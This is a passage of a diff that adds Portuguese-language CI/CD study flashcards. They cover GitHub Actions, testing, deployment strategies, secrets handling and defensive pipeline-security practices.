+    { "id": "cicd-m1-fc11", "front": "Para que serve `actions/checkout`?", "back": "Traz o código do repositório para a máquina do job, que começa vazia.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc12", "front": "O passo falhou. Onde ver o motivo?", "back": "Na aba **Actions**: abra o workflow, o job e o passo com o X. O log mostra a saída do comando.", "tag": "GitHub Actions", "week": 1 },
+    { "id": "cicd-m1-fc13", "front": "O que é um **teste de unidade**?", "back": "Um teste de um pedaço pequeno do código, como uma função, sem banco nem rede.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc14", "front": "O que é um **teste de integração**?", "back": "Um teste que confere se as peças funcionam **juntas**, como o programa com o banco.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc15", "front": "O que é um **teste de ponta a ponta**?", "back": "Um teste que usa o sistema como uma pessoa: abre a página, clica, preenche.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc16", "front": "Por que ter **muitos** testes de unidade e **poucos** de ponta a ponta?", "back": "Quanto maior o teste, mais lento e caro de manter. É a **pirâmide de testes**.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc17", "front": "O que o `assert` faz?", "back": "Diz que algo tem de ser verdade. Se for, nada acontece. Se não for, dá erro, e o teste falha.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc18", "front": "O que é **regressão**?", "back": "Algo que funcionava e parou por causa de uma mudança. Rodar **todos** os testes a cada vez pega isso.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc19", "front": "Você achou um defeito. O que fazer, além de consertar?", "back": "Escrever um teste que pegue esse defeito. Assim, ele não volta sem ninguém ver.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc20", "front": "O que a **cobertura** mede?", "back": "Que parte do código rodou durante os testes. Ela não diz se o resultado foi conferido.", "tag": "Testes", "week": 2 },
+    { "id": "cicd-m1-fc21", "front": "Para que serve um **pull request**?", "back": "Pedir para juntar a sua branch à principal. Antes disso, os testes rodam e outra pessoa pode revisar.", "tag": "Pull request", "week": 2 },
+    { "id": "cicd-m1-fc22", "front": "O que é uma **branch protegida**?", "back": "Uma branch com regras. Por exemplo: só entra código com os testes passando.", "tag": "Pull request", "week": 2 },
+    { "id": "cicd-m1-fc23", "front": "O que é um **registro de imagens**?", "back": "O lugar que guarda as imagens e de onde os servidores baixam. Exemplos: Docker Hub e `ghcr.io`.", "tag": "Registro", "week": 3 },
+    { "id": "cicd-m1-fc24", "front": "O que é o `ghcr.io`?", "back": "O registro de imagens do GitHub.", "tag": "Registro", "week": 3 },
+    { "id": "cicd-m1-fc25", "front": "Por que pôr duas etiquetas na mesma imagem, como `latest` e `4f2a9c1`?", "back": "`latest` é a mais nova, fácil de achar. O código do commit diz **qual** é e nunca muda de sentido.", "tag": "Registro", "week": 3 },
+    { "id": "cicd-m1-fc26", "front": "O que o `needs:` faz?", "back": "Faz um job esperar outro. Se o primeiro falhar, o segundo nem começa.", "tag": "Jobs", "week": 3 },
+    { "id": "cicd-m1-fc27", "front": "O que pôr **primeiro** no pipeline?", "back": "O que é mais rápido, como a leitura do código. Assim, um erro simples aparece em segundos.", "tag": "Jobs", "week": 3 },
+    { "id": "cicd-m1-fc28", "front": "O que pode rodar **ao mesmo tempo**?", "back": "Etapas que não dependem uma da outra, como os testes e a leitura do código. Gasta menos tempo.", "tag": "Jobs", "week": 3 },
+    { "id": "cicd-m1-fc29", "front": "O que é uma **matriz** de versões?", "back": "O mesmo job repetido com versões diferentes, como três do Node. Mostra se o programa roda em todas.", "tag": "Jobs", "week": 3 },
+    { "id": "cicd-m1-fc30", "front": "O que é um **linter**?", "back": "Um programa que lê o código, sem rodar, e aponta erros e más práticas.", "tag": "Linter", "week": 3 },
+    { "id": "cicd-m1-fc31", "front": "O linter reclama de tudo e trava o pipeline. O que ajustar?", "back": "A partir de que gravidade ele falha. Por exemplo: erro trava, e aviso só aparece no log.", "tag": "Linter", "week": 3 },
+    { "id": "cicd-m1-fc32", "front": "Por que não construir de novo em cada ambiente?", "back": "O que vai para o ar tem de ser **o mesmo** que foi testado. Entre um ambiente e outro, só muda a configuração.", "tag": "Uma imagem só", "week": 3 },
+    { "id": "cicd-m1-fc33", "front": "Entrega contínua e implantação contínua: qual a diferença?", "back": "- **Entrega**: fica pronto, e uma pessoa decide quando vai ao ar.\n- **Implantação**: vai ao ar sozinho, se tudo passou.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc34", "front": "Qual a diferença entre **deploy** e **release**?", "back": "- **Deploy**: o código está no servidor.\n- **Release**: os usuários já podem usar.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc35", "front": "O que é uma **feature flag**?", "back": "Uma chave no código que liga ou desliga uma novidade. O código vai ao ar desligado, e se liga depois.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc36", "front": "O que é o ambiente de **homologação** (*staging*)?", "back": "Uma cópia parecida com a produção, para conferir a versão nova antes de publicar.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc37", "front": "Para que servem os **ambientes** do GitHub?", "back": "Separar teste e produção. Cada um tem as próprias variáveis, segredos e regras, como a aprovação.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc38", "front": "O que o `workflow_dispatch` permite?", "back": "Rodar o workflow **à mão**, com um botão na aba Actions.", "tag": "Publicar", "week": 4 },
+    { "id": "cicd-m1-fc39", "front": "O que é **rollback**?", "back": "Voltar à versão anterior quando a nova dá problema.", "tag": "Estratégias", "week": 4 },
+    { "id": "cicd-m1-fc40", "front": "Como funciona o **azul e verde** (*blue-green*)?", "back": "Dois ambientes iguais. A versão nova liga no parado, e uma chave passa todos de uma vez.", "tag": "Estratégias", "week": 4 },
+    { "id": "cicd-m1-fc41", "front": "De onde vem o nome **canário**?", "back": "Das minas: o canário sentia o gás antes das pessoas. Aqui, poucos usuários recebem a versão nova primeiro.", "tag": "Estratégias", "week": 4 },
+    { "id": "cicd-m1-fc42", "front": "Quando **parar e trocar** (*recreate*) é aceitável?", "back": "Quando ficar fora do ar não é problema, como num ambiente de teste. É simples e não gasta servidor a mais.", "tag": "Estratégias", "week": 4 },
+    { "id": "cicd-m1-fc43", "front": "Onde guardar a senha que o pipeline usa?", "back": "Nos **segredos** do repositório ou do ambiente, em Settings. No arquivo, vai só o nome: `${{ secrets.NOME }}`.", "tag": "Segredos", "week": 5 },
+    { "id": "cicd-m1-fc44", "front": "Dá para ler um segredo do GitHub depois de salvo?", "back": "Pela tela, não: só dá para trocar. Mas um workflow consegue usar, e por isso consegue vazar.", "tag": "Segredos", "week": 5 },
+    { "id": "cicd-m1-fc45", "front": "O que é o `GITHUB_TOKEN`?", "back": "Uma chave que o GitHub cria para cada job e que perde a validade no fim. O `permissions:` diz o que ela pode fazer.", "tag": "Segredos", "week": 5 },
+    { "id": "cicd-m1-fc46", "front": "Por que pôr a senha da produção no **ambiente**, e não no repositório?", "back": "O job só alcança a senha depois de passar pelas regras do ambiente, como a aprovação.", "tag": "Segredos", "week": 5 },
+    { "id": "cicd-m1-fc47", "front": "O que é **cadeia de suprimentos** de software?", "back": "Tudo o que entra no seu programa sem você ter escrito: imagens, bibliotecas, actions. Um problema ali chega até você.", "tag": "Segurança do pipeline", "week": 5 },
+    { "id": "cicd-m1-fc48", "front": "Como travar a versão de uma action?", "back": "Use o código completo do commit no lugar da etiqueta: `uses: alguem/ferramenta@<código do commit>`.", "tag": "Segurança do pipeline", "week": 5 },
+    { "id": "cicd-m1-fc49", "front": "O que é **menor privilégio**?", "back": "Dar a cada pessoa ou job só o acesso que a tarefa pede.", "tag": "Segurança do pipeline", "week": 5 },
+    { "id": "cicd-m1-fc50", "front": "Qual a diferença entre **SAST** e **DAST**?", "back": "- **SAST** lê o código parado.\n- **DAST** ataca o programa ligado, de fora.", "tag": "Segurança do pipeline", "week": 5 },
+    { "id": "cicd-m1-fc51", "front": "O que é **DevSecOps**?", "back": "Pôr a segurança em todas as etapas, desde o começo, e não só numa revisão no fim.", "tag": "Segurança do pipeline", "week": 5 },
+    { "id": "cicd-m1-fc52", "front": "Que ferramenta procura bibliotecas com falhas conhecidas?", "back": "O **Trivy**, por exemplo. Ele olha as dependências e também a imagem pronta.", "tag": "Segurança do pipeline", "week": 5 }
+  ]
+}
